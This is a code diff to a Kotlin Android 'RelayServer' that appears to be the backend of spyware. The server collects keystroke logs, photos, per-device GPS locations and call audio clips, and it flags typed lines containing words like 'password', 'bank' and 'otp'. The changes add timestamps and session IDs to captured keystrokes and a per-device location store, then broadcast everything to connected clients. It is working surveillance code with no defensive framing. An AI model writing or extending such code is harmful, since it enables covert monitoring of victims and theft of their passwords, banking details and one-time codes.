@@ -25,8 +25,10 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
     private val alerts: ArrayDeque<JSONObject> get() = meta.alerts
     private val keysList: ArrayDeque<String> get() = meta.keys
     private val keyIdsList: ArrayDeque<String> get() = meta.keyIds
+    private val keyAtsList: ArrayDeque<Long> get() = meta.keyAts
+    private val keySessionsList: ArrayDeque<String> get() = meta.keySessions
     private val keySeq = java.util.concurrent.atomic.AtomicLong(0)
-    private data class KeyFilter(val lines: List<String>, val ids: List<String>, val touched: Boolean)
+    private data class KeyFilter(val lines: List<String>, val ids: List<String>, val ats: List<Long>, val sessions: List<String>, val touched: Boolean)
     private val diagList = ArrayDeque<JSONObject>()
     private var photo: String?
         get() = meta.photo
@@ -34,6 +36,7 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
     private var gps: JSONObject?
         get() = meta.gps
         set(v) { meta.gps = v }
+    private val locations: JSONObject get() = meta.locations
     private var down = prefs.getLong("down", System.currentTimeMillis())
     private val pingThread = android.os.HandlerThread("relay-ping").also { it.start() }
     private val pingHandler = android.os.Handler(pingThread.looper)
@@ -163,9 +166,17 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
     private fun newKeyId(): String =
         "srv-" + java.lang.Long.toString(System.currentTimeMillis(), 36) + "-" + java.lang.Long.toString(keySeq.incrementAndGet(), 36)
 
-    private fun keyLines(raw: List<String>, idArr: JSONArray?): KeyFilter {
+    private fun keyTimeMs(raw: Double, fallback: Long): Long {
+        if (!raw.isFinite() || raw <= 0.0) return fallback
+        return if (raw < 1e11) Math.round(raw * 1000) else Math.round(raw)
+    }
+
+    private fun keyLines(raw: List<String>, idArr: JSONArray?, atArr: JSONArray? = null,
+                         sessionArr: JSONArray? = null, nowMs: Long = System.currentTimeMillis()): KeyFilter {
         val out = ArrayList<String>()
         val outIds = ArrayList<String>()
+        val outAts = ArrayList<Long>()
+        val outSessions = ArrayList<String>()
         var touched = false
         for (i in raw.indices) {
             val lid = idArr?.optString(i)?.trim()?.take(100).orEmpty()
@@ -179,8 +190,14 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
             }
             out.add(raw[i])
             outIds.add(id)
+            val atRaw = when {
+                atArr == null || atArr.isNull(i) -> Double.NaN
+                else -> atArr.optDouble(i, Double.NaN)
+            }
+            outAts.add(keyTimeMs(atRaw, nowMs))
+            outSessions.add(sessionArr?.optString(i).orEmpty().take(32))
         }
-        return KeyFilter(out, outIds, touched)
+        return KeyFilter(out, outIds, outAts, outSessions, touched)
     }
 
     private fun keys(s: NanoHTTPD.IHTTPSession): NanoHTTPD.Response {
@@ -207,18 +224,28 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
         val raw = (0 until minOf(arr.length(), 50)).map { arr.optString(it) }
         if (raw.none { it.isNotEmpty() }) return status(NanoHTTPD.Response.Status.NO_CONTENT)
         val ids = o.optJSONArray("lineIds") ?: o.optJSONArray("ids")
-        val filtered = keyLines(raw, ids)
+        val atsIn = o.optJSONArray("ats") ?: o.optJSONArray("times")
+        val sessionsIn = o.optJSONArray("sessions")
+        val filtered = keyLines(raw, ids, atsIn, sessionsIn)
         val lines = filtered.lines
         val kids = filtered.ids
         if (filtered.touched) saveSeenIds()
         if (lines.isEmpty()) return status(NanoHTTPD.Response.Status.OK)
         healthMap.put("keylog", "")
         val m = JSONObject().put("type", "keys").put("lines", org.json.JSONArray(lines))
-            .put("lineIds", org.json.JSONArray(kids)).put("at", System.currentTimeMillis())
+            .put("lineIds", org.json.JSONArray(kids))
+            .put("ats", JSONArray().also { a -> filtered.ats.forEach { a.put(it) } })
+            .put("sessions", JSONArray().also { a -> filtered.sessions.forEach { a.put(it) } })
+            .put("at", System.currentTimeMillis())
         synchronized(lock) {
-            for (i in lines.indices) { keysList.addFirst(lines[i]); keyIdsList.addFirst(kids[i]) }
+            for (i in lines.indices) {
+                keysList.addFirst(lines[i]); keyIdsList.addFirst(kids[i]);
+                keyAtsList.addFirst(filtered.ats[i]); keySessionsList.addFirst(filtered.sessions[i])
+            }
             while (keysList.size > 2000) keysList.removeLast()
             while (keyIdsList.size > 2000) keyIdsList.removeLast()
+            while (keyAtsList.size > 2000) keyAtsList.removeLast()
+            while (keySessionsList.size > 2000) keySessionsList.removeLast()
             meta.save()
         }
         broadcast(m.toString())
@@ -348,6 +375,7 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
             (if (rawCaptured < 1e11) Math.round(rawCaptured * 1000) else Math.round(rawCaptured)) else System.currentTimeMillis()
         val callID = (session.parameters["call"]?.firstOrNull() ?: session.parameters["callID"]?.firstOrNull() ?: "").take(64)
         val direction = (session.parameters["direction"]?.firstOrNull() ?: "").take(16)
+        val audioScope = if (callID.isNotEmpty()) "local-only" else ""
         val item = JSONObject()
             .put("type", "clip")
             .put("name", safeName)
@@ -364,6 +392,7 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
         if (recovered) item.put("recoveredAt", System.currentTimeMillis())
         if (callID.isNotEmpty()) item.put("call", callID)
         if (direction.isNotEmpty()) item.put("direction", direction)
+        if (audioScope.isNotEmpty()) item.put("audioScope", audioScope)
         synchronized(lock) {
             clipCatalog.upsert(item)
             clipCatalog.save()
@@ -490,6 +519,9 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
             .put("settings", settings ?: JSONObject())
             .put("keys", org.json.JSONArray().also { a -> synchronized(lock) { keysList.take(200).forEach { a.put(it) } } })
             .put("keyIds", org.json.JSONArray().also { a -> synchronized(lock) { keyIdsList.take(200).forEach { a.put(it) } } })
+            .put("keyAts", org.json.JSONArray().also { a -> synchronized(lock) { keyAtsList.take(200).forEach { a.put(it) } } })
+            .put("keySessions", org.json.JSONArray().also { a -> synchronized(lock) { keySessionsList.take(200).forEach { a.put(it) } } })
+            .put("locations", JSONObject(synchronized(lock) { locations.toString() }))
             .put("hist", JSONArray().also { a -> synchronized(lock) { meta.hist.forEach { a.put(it) } } })
             .put("health", healthMap)
         if (refreshId.isNotEmpty()) s.put("refreshId", refreshId)
@@ -620,13 +652,20 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
             if (jpeg != null && SavePolicy.isJpeg(jpeg)) { photo = b64; dirty = true }
             else rejected = "invalid or empty JPEG"
         }
-        if (t == "gps" || t == "loc") { gps = o; dirty = true }
+        if (t == "gps" || t == "loc") {
+            gps = o
+            val dev = o.optString("dev")
+            if (dev.isNotEmpty()) synchronized(lock) { locations.put(dev.take(64), o) }
+            dirty = true
+        }
         if (t == "keys") {
             val lines = o.optJSONArray("lines")
             if (lines != null) {
                 val raw = (0 until minOf(lines.length(), 50)).map { lines.optString(it) }
                 val ids = o.optJSONArray("lineIds") ?: o.optJSONArray("ids")
-                val filtered = keyLines(raw, ids)
+                val atsIn = o.optJSONArray("ats") ?: o.optJSONArray("times")
+                val sessionsIn = o.optJSONArray("sessions")
+                val filtered = keyLines(raw, ids, atsIn, sessionsIn)
                 val vals = filtered.lines
                 val kids = filtered.ids
                 if (filtered.touched) seenDirty = true
@@ -634,11 +673,18 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
                     suppressBroadcast = true
                 } else if (vals.isNotEmpty()) {
                     outPlain = JSONObject(o.toString()).put("lines", JSONArray().also { a -> vals.forEach { a.put(it) } })
-                        .put("lineIds", JSONArray().also { a -> kids.forEach { a.put(it) } }).toString()
+                        .put("lineIds", JSONArray().also { a -> kids.forEach { a.put(it) } })
+                        .put("ats", JSONArray().also { a -> filtered.ats.forEach { a.put(it) } })
+                        .put("sessions", JSONArray().also { a -> filtered.sessions.forEach { a.put(it) } }).toString()
                     synchronized(lock) {
-                        for (i in vals.indices) { keysList.addFirst(vals[i]); keyIdsList.addFirst(kids[i]) }
+                        for (i in vals.indices) {
+                            keysList.addFirst(vals[i]); keyIdsList.addFirst(kids[i]);
+                            keyAtsList.addFirst(filtered.ats[i]); keySessionsList.addFirst(filtered.sessions[i])
+                        }
                         while (keysList.size > 2000) keysList.removeLast()
                         while (keyIdsList.size > 2000) keyIdsList.removeLast()
+                        while (keyAtsList.size > 2000) keyAtsList.removeLast()
+                        while (keySessionsList.size > 2000) keySessionsList.removeLast()
                         val kws = settings?.optJSONArray("keywords")?.takeIf { it.length() > 0 } ?: org.json.JSONArray(listOf("password", "bank", "code", "otp"))
                         for (l in vals) for (i in 0 until kws.length()) {
                             val k = kws.optString(i)
